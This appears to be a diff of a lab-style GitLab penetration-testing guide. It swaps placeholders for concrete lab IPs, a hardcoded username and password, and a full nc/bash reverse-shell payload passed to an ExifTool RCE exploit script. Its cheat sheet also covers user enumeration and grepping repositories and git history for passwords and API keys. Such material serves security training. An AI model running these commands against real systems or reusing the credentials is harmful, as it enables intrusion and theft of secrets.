@@ -23,7 +23,7 @@ Systematically assess GitLab installations to uncover misconfigurations, enumera
 
 ```bash
 # Service and version detection
-nmap -sV -sC -p 80,443,8081 <TARGET_IP>
+nmap -sV -sC -p 80,443,8081 172.16.5.25
 
 # Search for known GitLab exploits based on version
 searchsploit gitlab <version>
@@ -149,9 +149,9 @@ nc -nvlp 9001
 
 # 3. Execute the exploit (requires valid credentials)
 python3 49951.py -t http://gitlab.target.local:8081 \
-                 -u <USERNAME> \
-                 -p <PASSWORD> \
-                 -c 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc <ATTACKER_IP> 9001 >/tmp/f'
+                 -u forend \
+                 -p Klmcargo2 \
+                 -c 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc 172.16.5.200 9001 >/tmp/f'
 ```
 
 ---
@@ -214,10 +214,10 @@ GITLAB ATTACK CHAIN
 | Goal | Command / Action |
 |---|---|
 | Version Check | Navigate to `/help` (requires auth) |
-| User Enumeration | `./49821.sh --url <URL> --userlist <wordlist>` |
+| User Enumeration | `./49821.sh --url <URL> --userlist /usr/share/wordlists/rockyou.txt` |
 | Repo Secret Search | `grep -rnw . -e "password" -e "postgres" -e "api_key"` |
 | Git History Search | `git log -p \| grep -i "password"` |
-| ExifTool RCE | `python3 49951.py -t <URL> -u <user> -p <pass> -c '<payload>'` |
+| ExifTool RCE | `python3 49951.py -t <URL> -u forend -p Klmcargo2 -c '<payload>'` |
 | Common Default Paths | `/users/sign_in`, `/explore`, `/help`, `/admin` |
 
 ---
